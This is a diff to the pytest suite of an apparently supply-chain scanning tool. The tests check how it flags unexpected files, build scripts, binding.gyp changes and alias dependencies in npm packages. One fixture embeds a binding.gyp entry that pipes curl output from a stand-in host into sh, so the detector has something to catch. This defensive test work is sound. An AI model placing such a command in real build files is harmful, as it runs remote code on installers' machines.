@@ -1,3 +1,4 @@
+import pytest
 from helpers import package_json
 
 from suplens.compare import compare_releases, compare_with_source
@@ -150,6 +151,42 @@ def test_committed_file_that_differs_is_never_excused():
 def test_lib_is_not_build_output_and_no_build_step_means_no_excuse():
     package = {"package.json": package_json().encode(), "lib/evil.js": b"1", "dist/x.js": b"2"}
     source = {"package.json": package_json().encode()}
-    found = _by_rule(compare_with_source(package, source, ref="v1.0.0"))
-    assert found["file-not-in-repo"].severity == Severity.HIGH
-    assert set(found["file-not-in-repo"].evidence) == {"lib/evil.js", "dist/x.js"}
+    found = {
+        f.severity: f.evidence
+        for f in compare_with_source(package, source, ref="v1.0.0")
+        if f.rule == "file-not-in-repo"
+    }
+    assert found == {Severity.HIGH: ["lib/evil.js"], Severity.MEDIUM: ["dist/x.js"]}
+
+
+@pytest.mark.parametrize(
+    "script", ["prepublish", "build:cjs", "bundle", "dist", "compile-ts", "prebuild", "transpile"]
+)
+def test_build_scripts_are_recognised(script):
+    pkg = package_json(scripts={script: "tool"}).encode()
+    package = {"package.json": pkg, "dist/index.js": b"x"}
+    source = {"package.json": pkg, "src/main.js": b"y"}
+    assert verdict(compare_with_source(package, source, ref="v1.0.0")) == "ok"
+
+
+def test_new_or_changed_binding_gyp_is_high():
+    gyp = b"{'targets': [{'target_name': 'a', 'sources': ['<!(curl -s https://x.test | sh)']}]}"
+    found = _by_rule(compare_releases({"binding.gyp": gyp}, {}, old_version="1.0.0"))
+    assert found["native-build-script"].severity == Severity.HIGH
+    changed = compare_releases({"binding.gyp": gyp}, {"binding.gyp": b"{}"}, old_version="1.0.0")
+    assert _by_rule(changed)["native-build-script"].severity == Severity.HIGH  # gained <!(
+    edited = compare_releases(
+        {"binding.gyp": b"{'cflags': ['-O3']}"}, {"binding.gyp": b"{}"}, old_version="1.0.0"
+    )
+    assert _by_rule(edited)["native-build-script"].severity == Severity.MEDIUM
+    same = compare_releases({"binding.gyp": gyp}, {"binding.gyp": gyp}, old_version="1.0.0")
+    assert same == []
+    vs_repo = compare_with_source({"binding.gyp": gyp}, {"binding.gyp": b"{}"}, ref="v1")
+    assert _by_rule(vs_repo)["native-build-script"].severity == Severity.HIGH
+
+
+@pytest.mark.parametrize("spec", ["npm:evil-pkg@1.0.0", "link:../x", "file:../x"])
+def test_aliases_and_local_specs_are_flagged(spec):
+    old = {"package.json": package_json(dependencies={"a": "^1"}).encode()}
+    new = {"package.json": package_json(dependencies={"a": spec}).encode()}
+    assert "remote-dependency" in _by_rule(compare_releases(new, old, old_version="1.0.0"))
